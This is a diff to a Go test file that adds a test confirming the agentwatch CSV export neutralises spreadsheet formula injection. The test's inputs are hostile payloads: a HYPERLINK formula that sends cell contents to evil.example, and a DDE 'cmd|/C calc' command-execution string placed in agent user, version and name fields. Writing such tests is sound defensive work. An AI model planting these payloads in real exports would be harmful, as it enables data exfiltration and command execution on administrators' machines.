@@ -1,6 +1,7 @@
 package ee
 
 import (
+	"encoding/csv"
 	"encoding/json"
 	"strings"
 	"testing"
@@ -99,6 +100,35 @@ func TestAlertWebhookRefusesPrivateByDefault(t *testing.T) {
 	for _, u := range []string{"https://10.0.0.5/hook", "https://[fd00::1]/hook", "http://127.0.0.1:9000/hook", "https://0x7f000001/hook", "https://100.64.0.1/hook"} {
 		if code, _ := awCall(t, "PUT", hs.URL+"/api/v1/ee/agentwatch/alerts", admin, `{"webhook_url":"`+u+`"}`); code != 400 {
 			t.Errorf("%s accepted: %d", u, code)
+		}
+	}
+}
+
+// Adversarial: what an agent reports (its account, version, an agent's
+// name) cannot become a formula in the CSV an administrator opens.
+func TestAgentsCSVNeutralisesFormulas(t *testing.T) {
+	_, hs := setup(t, Config{})
+	var rep aw.Report
+	json.Unmarshal(awReport(t, "laptop-9", "bo"), &rep)
+	rep.Agents[0].User = `=HYPERLINK("https://evil.example/?"&A1,"x")`
+	rep.Agents[0].Version = "+1+cmd|' /C calc'!A0"
+	rep.Agents[0].Name = "@SUM(1)"
+	rep.Agents[1].User = "-2+3"
+	rep.Agents[1].Version = "\t=1"
+	b, _ := json.Marshal(rep)
+	if code, body := awCall(t, "POST", hs.URL+"/api/v1/ee/agentwatch/reports", admin, string(b)); code != 200 {
+		t.Fatalf("upload: %d %s", code, body)
+	}
+	_, body := get(t, hs.URL+"/api/v1/ee/agentwatch?format=csv")
+	rows, err := csv.NewReader(strings.NewReader(body)).ReadAll()
+	if err != nil || len(rows) != 3 {
+		t.Fatalf("csv: %v %q", err, body)
+	}
+	for _, row := range rows[1:] {
+		for _, c := range row {
+			if c != "" && strings.ContainsRune("=+-@\t\r", rune(c[0])) {
+				t.Errorf("cell %q can run as a formula", c)
+			}
 		}
 	}
 }
